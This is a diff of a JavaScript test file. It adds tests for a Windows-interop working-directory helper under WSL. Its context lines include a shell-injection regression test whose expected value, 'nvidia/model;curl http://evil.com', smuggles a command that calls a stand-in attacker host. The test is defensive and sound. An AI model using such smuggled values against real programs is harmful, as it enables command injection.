@@ -232,3 +232,21 @@ describe("shell injection regression tests", () => {
     expect(output).toBe("nvidia/model;curl http://evil.com");
   });
 });
+
+describe("windowsInteropWorkingDirectory", () => {
+  it.each([
+    "powershell.exe",
+    "taskkill.exe",
+    "tasklist.exe",
+    "netstat.exe",
+    "C:\\Windows\\System32\\netstat.exe",
+  ])("returns root cwd for Windows interop executable %s under WSL", (executable) => {
+    expect(runner.windowsInteropWorkingDirectory(executable, true)).toBe("/");
+    expect(runner.windowsInteropWorkingDirectory(executable, false)).toBeUndefined();
+  });
+
+  it("keeps default cwd for non-Windows executables under WSL", () => {
+    expect(runner.windowsInteropWorkingDirectory("docker", true)).toBeUndefined();
+    expect(runner.windowsInteropWorkingDirectory("curl", true)).toBeUndefined();
+  });
+});
